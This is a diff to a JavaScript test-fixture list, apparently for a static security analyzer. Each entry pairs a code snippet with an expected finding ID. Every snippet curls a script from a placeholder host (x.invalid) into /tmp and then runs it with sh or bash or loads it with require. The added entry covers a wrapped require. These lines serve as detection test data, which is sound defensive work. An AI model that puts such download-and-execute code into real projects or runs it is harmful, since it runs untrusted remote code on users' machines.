@@ -319,5 +319,6 @@ export const javascript: Shape[] = [
   ["downloaded file handed to a helper: forEach", `const cp=require('child_process'),fs=require('fs');\ncp.execSync("curl -o /tmp/x/a.sh https://x.invalid/a.sh");\n["/tmp/x/a.sh"].forEach(f=>cp.execFileSync("bash",[f]))`, "SA-001:medium"],
   ["downloaded file handed to a helper: two shells", `const cp=require('child_process'),fs=require('fs');\ncp.execSync("curl -o /tmp/x/a.sh https://x.invalid/a.sh");\nfunction run(d,n){cp.execSync("cd "+d+" && sh ./"+n)}run("/tmp/x","a.sh")`, "SA-001:medium"],
   ["downloaded file handed to a helper: program and file from one call", `const cp=require('child_process');function run(c,f){cp.execSync(c+" "+f)}cp.execSync("curl -o /tmp/x/a.sh https://x.invalid/a.sh");run("ls","own.sh");run("sh","/tmp/x/a.sh")`, "SA-001:medium"],
-  ["downloaded file handed to a helper: outer fixed list", `const cp=require('child_process');function go(c,l){cp.spawnSync(c,l)}function sh(f){go("sh",[f])}cp.execSync("curl -o /tmp/x/a.sh https://x.invalid/a.sh");sh("/tmp/x/a.sh")`, "SA-001:medium"]
+  ["downloaded file handed to a helper: outer fixed list", `const cp=require('child_process');function go(c,l){cp.spawnSync(c,l)}function sh(f){go("sh",[f])}cp.execSync("curl -o /tmp/x/a.sh https://x.invalid/a.sh");sh("/tmp/x/a.sh")`, "SA-001:medium"],
+  ["saved by a command and loaded: wrapped require", {'index.js':`const cp=require('child_process'),fs=require('fs');\nconst load=f=>require(f);cp.execSync("curl -o /tmp/x/a.js https://x.invalid/a.js");load("/tmp/x/a.js")`}, "SA-002:medium"]
 ];
